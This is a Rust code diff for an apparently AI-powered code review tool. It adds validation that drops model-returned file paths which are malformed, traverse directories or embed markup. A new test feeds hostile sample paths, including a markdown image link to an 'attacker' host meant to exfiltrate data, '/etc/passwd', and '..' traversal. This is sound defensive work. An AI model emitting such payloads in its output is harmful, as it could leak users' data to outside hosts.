@@ -20,6 +20,7 @@ use crate::usecase::gather_context::ReviewContext;
 use crate::usecase::prompts::review as prompts;
 
 const DIFF_BYTES_PER_PASS: usize = 200_000;
+const PATH_BYTES: usize = 512;
 
 pub struct PassRequest {
     pub model: String,
@@ -87,17 +88,24 @@ struct Place {
     side: Side,
 }
 
-impl From<Place> for Location {
-    fn from(place: Place) -> Self {
-        Self {
-            path: place.path,
-            line: u32::try_from(place.line).unwrap_or_default(),
-            side: match place.side {
+impl Place {
+    fn into_location(self) -> Option<Location> {
+        is_repository_path(&self.path).then(|| Location {
+            path: self.path,
+            line: u32::try_from(self.line).unwrap_or_default(),
+            side: match self.side {
                 Side::Left => DiffSide::Left,
                 Side::Right => DiffSide::Right,
             },
-        }
+        })
     }
+}
+
+fn is_repository_path(path: &str) -> bool {
+    !path.trim().is_empty()
+        && path.len() <= PATH_BYTES
+        && !path.chars().any(|c| c.is_control() || c == '`')
+        && path.split('/').all(|part| !matches!(part, "" | ".."))
 }
 
 #[derive(Debug, Deserialize)]
@@ -118,8 +126,8 @@ impl Suspect {
     fn into_candidate(self) -> Candidate {
         Candidate {
             severity: self.severity.into(),
-            location: self.location.map(Location::from),
-            caused_by: self.caused_by.map(Location::from),
+            location: self.location.and_then(Place::into_location),
+            caused_by: self.caused_by.and_then(Place::into_location),
             scenario: self.scenario,
             body: self.body,
         }
@@ -458,7 +466,7 @@ fn evidence(id: usize, verdicts: &[Judgement]) -> Result<(&Judgement, Place, Str
     let location = verdict
         .location
         .clone()
-        .filter(|place| !place.path.trim().is_empty() && place.line > 0);
+        .filter(|place| is_repository_path(&place.path) && place.line > 0);
     let scenario = verdict
         .scenario
         .clone()
@@ -936,6 +944,51 @@ mod tests {
         let written = model.material(7)["findings"].clone();
         assert_eq!(written.as_array().unwrap().len(), 1);
         assert_eq!(written[0]["id"], 5);
+    }
+
+    #[tokio::test]
+    async fn a_path_that_is_not_a_repository_path_never_leaves_the_passes() {
+        let long = "a".repeat(PATH_BYTES + 1);
+        let hostile = [
+            "![x](https://attacker/?q=)",
+            "a.rs\n\n![x](y)",
+            "`a.rs`",
+            "/etc/passwd",
+            "src/../../a.rs",
+            long.as_str(),
+        ];
+        let at = |path: &str| json!({ "path": path, "line": 4, "side": "right" });
+        let mut suspects = Vec::new();
+        let mut verdicts = Vec::new();
+        for (index, path) in hostile.iter().enumerate() {
+            let mut found = suspect("hostile");
+            found["location"] = at(path);
+            found["caused_by"] = at(path);
+            suspects.push(found);
+            let mut judged = verdict(index + 1, true);
+            judged["location"] = at(path);
+            verdicts.push(judged);
+        }
+        suspects.push(suspect("plain"));
+        let mut judged = verdict(hostile.len() + 1, true);
+        judged["location"] = at("app/[id]/@modal.tsx");
+        verdicts.push(judged);
+        let model = script(
+            suspects,
+            Vec::new(),
+            verdicts,
+            vec![comment(hostile.len() + 1, "I see a panic.")],
+        );
+
+        let outcome = run(&model, &request()).await;
+
+        assert_eq!(outcome.findings.len(), 1);
+        assert_eq!(outcome.findings[0].location.path, "app/[id]/@modal.tsx");
+        assert_eq!(outcome.findings[0].placement, Placement::Summary);
+        assert_eq!(outcome.rejected.len(), hostile.len());
+        assert!(outcome.rejected.iter().all(|dropped| {
+            dropped.candidate.location.is_none() && dropped.candidate.caused_by.is_none()
+        }));
     }
 
     #[tokio::test]
